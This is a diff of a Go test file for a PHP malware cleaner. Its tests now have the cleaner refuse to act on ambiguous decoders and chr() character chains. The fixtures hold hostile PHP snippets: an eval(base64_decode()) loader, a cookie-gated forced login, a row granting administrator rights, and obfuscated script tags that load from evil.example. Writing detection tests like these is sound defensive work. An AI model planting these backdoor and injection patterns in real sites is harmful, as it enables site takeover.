@@ -47,20 +47,29 @@ class Shop_Export {
 }
 `
 
-func TestAutoCleanKeepsLegitimateFirstBlock(t *testing.T) {
-	const rest = "?>\n<?php\n$export = new Shop_Export();\n"
-	if got := autoCleanSample(t, shopExportBlock+rest+remoteLoaderLine+"\n"); got != shopExportBlock+rest {
-		t.Fatalf("want only the injected line gone, file is now:\n%s", got)
-	}
-}
-
-const accentTable = "\t$chars['in'] = chr(128).chr(131).chr(138).chr(142).chr(154).chr(158);\n"
-
-func TestAutoCleanKeepsCharacterTable(t *testing.T) {
-	const site = "<?php\nfunction site_remove_accents( $string ) {\n" + accentTable +
-		"\t$chars['out'] = 'EfSZsz';\n\treturn strtr( $string, $chars['in'], $chars['out'] );\n}\n"
-	if got := autoCleanSample(t, site+remoteLoaderLine+"\n"); got != site {
-		t.Fatalf("want only the injected line gone, file is now:\n%s", got)
+// The cleaner cannot tell what a decoder in a suspect block or a character chain
+// hides. It leaves such a file as it is, and the finding with it.
+func TestAutoCleanLeavesFileWithUnreadableSiteCode(t *testing.T) {
+	for name, content := range map[string]string{
+		"decoding first block": shopExportBlock + "?>\n<?php\n$export = new Shop_Export();\n" + remoteLoaderLine + "\n",
+		"character table": "<?php\nfunction site_remove_accents( $string ) {\n" +
+			"\t$chars['in'] = chr(128).chr(131).chr(138).chr(142).chr(154).chr(158);\n" +
+			"\t$chars['out'] = 'EfSZsz';\n\treturn strtr( $string, $chars['in'], $chars['out'] );\n}\n" + remoteLoaderLine + "\n",
+	} {
+		t.Run(name, func(t *testing.T) {
+			if got := autoCleanSample(t, content); got != content {
+				t.Fatalf("file changed:\n%s", got)
+			}
+			path := themeFile(t, content)
+			finding := alert.Finding{Severity: alert.Critical, Check: "obfuscated_php", FilePath: path, Message: "x"}
+			actions := AutoQuarantineFiles(restoreResponseConfig(t), []alert.Finding{finding})
+			if len(actions) != 1 || actions[0].RemediationStatus != "refused" {
+				t.Fatalf("want one refusal, got %+v", actions)
+			}
+			if res := analyzePHPContent(path); res.check != "obfuscated_php" || res.severity != alert.Critical {
+				t.Fatalf("finding cleared: %+v", res)
+			}
+		})
 	}
 }
 
@@ -283,6 +292,19 @@ func TestSurgicalCleanRefusesUnclearFirstBlock(t *testing.T) {
 		"returned assignment":   "function zq() { return $a = base64_decode(get_option('zq')); }" + pad,
 		"capability row":        "update_user_meta(7, 'wp_capabilities', array('administrator' => true));" + pad,
 		"other decoder":         "$a = openssl_decrypt(get_option('zq'), 'aes-256-ctr', 'k'); echo $a;" + pad,
+		"stored only":           "$a = base64_decode(get_option('zq')); $n = strlen($a);" + pad,
+		"echoed compound":       "$a = base64_decode(get_option('zq')); echo $a .= '';" + pad,
+		"copied compound":       "$a = base64_decode(get_option('zq')); $b = $a .= ''; echo $b;" + pad,
+		"alias made before":     "$a = &$b; $a = base64_decode(get_option('zq')); echo $b;" + pad,
+		"global after if":       "$a = base64_decode(get_option('zq')); function s() { if (1) global $a; echo $a; } s();" + pad,
+		"signing key":           "class A { private $k; function a() { $this->k = trim( base64_decode( get_option( 'key' ) ) ); } function b( $d, $s ) { return hash_equals( $s, hash_hmac( 'sha256', $d, $this->k ) ); } }" + pad,
+		"length check":          "$raw = base64_decode(get_option('key')); if (strlen($raw) < 32) { $ok = false; } $raw = '';" + pad,
+		"other key":             "$c['key'] = base64_decode(get_option('key')); $c['name'] = 'Shop'; echo $c['name'];" + pad,
+		// The injected eval goes, and with it all that made the block suspect.
+		"login beside the eval":  "\n" + remoteLoaderLine + "\nif ($_COOKIE['k'] === 'x') { wp_set_auth_cookie(1); }",
+		"markup beside the eval": "\n" + remoteLoaderLine + "\necho \"\\x3c\\x73cript src=//evil.example>\";",
+		"data beside the eval":   "\n" + remoteLoaderLine + "\n$z = '" + strings.Repeat("QUJDREVGRw==", 20) + "';",
+		"end tag in a comment":   "/* base64_decode qwertyuiopasdfghjklzxcvbnm QWERTYUIOP 0123456789 ?><?php */ wp_set_auth_cookie(1);",
 	} {
 		t.Run(name, func(t *testing.T) {
 			got, _, err := surgicalClean([]byte(siteBlock(code)))
@@ -300,34 +322,18 @@ func TestSurgicalCleanRefusesUnclearFirstBlock(t *testing.T) {
 	}
 }
 
-func TestSurgicalCleanKeepsHarmlessDecodedValues(t *testing.T) {
-	const pad = " // qwertyuiopasdfghjklzxcvbnm QWERTYUIOP 0123456789"
-	for name, code := range map[string]string{
-		"signing key":  "class A { private $k; function a() { $this->k = trim( base64_decode( get_option( 'key' ) ) ); } function b( $d, $s ) { return hash_equals( $s, hash_hmac( 'sha256', $d, $this->k ) ); } }" + pad,
-		"length check": "$raw = base64_decode(get_option('key')); if (strlen($raw) < 32) { $ok = false; } $raw = '';" + pad,
-		"other names":  "function a() { $k = base64_decode(get_option('key')); unset($k); } function b($k) { echo $k; }" + pad,
-		"parameter":    "$k = base64_decode(get_option('key')); unset($k); function b($k) { echo $k; }" + pad,
-		"other key":    "$c['key'] = base64_decode(get_option('key')); $c['name'] = 'Shop'; echo $c['name'];" + pad,
-	} {
-		t.Run(name, func(t *testing.T) {
-			content := siteBlock(code)
-			want := strings.TrimSuffix(content, remoteLoaderLine+"\n")
-			if got, _, err := surgicalClean([]byte(content)); err != nil || got != want {
-				t.Fatalf("error %v, cleaned content:\n%s", err, got)
-			}
-		})
-	}
-	// Once the injected line is gone nothing in the block looks like malware,
-	// so the site's own request handling in later blocks is its own business.
+// Once the injected line is gone nothing in the block looks like malware, so
+// the site's own request handling in later blocks is its own business.
+func TestSurgicalCleanKeepsPlainSettingsBlock(t *testing.T) {
 	content := "<?php\n$host = 'db.example';\neval(base64_decode('" + strings.Repeat("QUJDREVGRw==", 20) + "'));\n?>\n<?php echo esc_html($_GET['s']);\n"
 	if got, _, err := surgicalClean([]byte(content)); err != nil || got != "<?php\n$host = 'db.example';\n?>\n<?php echo esc_html($_GET['s']);\n" {
 		t.Fatalf("error %v, cleaned content:\n%s", err, got)
 	}
 }
 
-// A character table may search and count. Once its value can reach the page or
-// other code, only an operator can tell what it spells.
-func TestSurgicalCleanRefusesChainThatLeavesItsTable(t *testing.T) {
+// Only an operator can tell what a chain of chr() calls spells and where its
+// value goes, so none may stay behind a "cleaned" report.
+func TestSurgicalCleanRefusesKeptCharacterChain(t *testing.T) {
 	var filled []string
 	for _, c := range []byte("<script src=//evil.example/a.js></script>") {
 		filled = append(filled, "chr("+strconv.Itoa(int(c))+")", "chr(1)")
@@ -344,25 +350,23 @@ func TestSurgicalCleanRefusesChainThatLeavesItsTable(t *testing.T) {
 		"element":         "$t['a'] = " + low + ";\nforeach ($t as $v) { echo $v ^ 'abcde'; }",
 		"constant":        "define('ZQ', " + low + ");",
 		"second chain":    "$a = " + low + ";\n$b = " + low + ";\necho strtr('x', $a, 'y'), $b;",
+		"octal":           "echo chr(074).chr(0163).chr(0143).chr(0162).chr(0151).chr(0160).chr(0164);",
+		"hexadecimal":     "echo chr(0x3c).chr(0x73).chr(0x63).chr(0x72).chr(0x69).chr(0x70).chr(0x74);",
+		"computed":        "echo chr(59+1).chr(114+1).chr(98+1).chr(113+1).chr(104+1);",
+		"interpolated":    "echo \"{${eval('$x=" + low + ";')}}\";",
+		"in a heredoc":    "echo <<<X\n{$t[" + low + "]}\nX;",
+		"comment between": "echo chr/**/(1).chr(2)./**/chr(3).chr(4).chr(5);",
+		"reference alias": "$a = &$b;\n$a = " + low + ";\necho $b;",
+		"object property": "function zq($o) { $o->t = " + low + "; }\nzq($p);\necho $p->t;",
+		"search":          "$t = " + low + ";\necho str_replace(array($t), '', $s);",
+		"trim":            "echo trim($s, " + low + ");",
+		"lookup":          "$t = " + low + ";\nif (strpos($t, $c) !== false) { echo 'x'; }",
+		"property":        "class A { private $t; function a() { $this->t = " + low + "; } function b($s) { return strtr($s, $this->t, 'abcde'); } }",
+		"quoted":          "$doc = '" + low + "';\necho $doc;",
 	} {
 		t.Run(name, func(t *testing.T) {
 			got, _, err := surgicalClean([]byte("<?php\n" + code + "\necho 'site';\n" + remoteLoaderLine + "\n"))
 			if err == nil || !strings.Contains(err.Error(), "manual review required") {
-				t.Fatalf("error %v, cleaned content:\n%s", err, got)
-			}
-		})
-	}
-	for name, code := range map[string]string{
-		"search":   "$t = " + low + ";\necho str_replace(array($t), '', $s);",
-		"trim":     "echo trim($s, " + low + ");",
-		"lookup":   "$t = " + low + ";\nif (strpos($t, $c) !== false) { echo 'x'; }",
-		"letters":  "$t = chr(65).chr(66).chr(67).chr(68).chr(69).chr(70);\necho strtr($s, $t, 'abcdef');",
-		"property": "class A { private $t; function a() { $this->t = " + low + "; } function b($s) { return strtr($s, $this->t, 'abcde'); } }",
-		"quoted":   "$doc = '" + low + "';\necho $doc;",
-	} {
-		t.Run(name, func(t *testing.T) {
-			site := "<?php\n" + code + "\necho 'site';\n"
-			if got, _, err := surgicalClean([]byte(site + remoteLoaderLine + "\n")); err != nil || got != site {
 				t.Fatalf("error %v, cleaned content:\n%s", err, got)
 			}
 		})
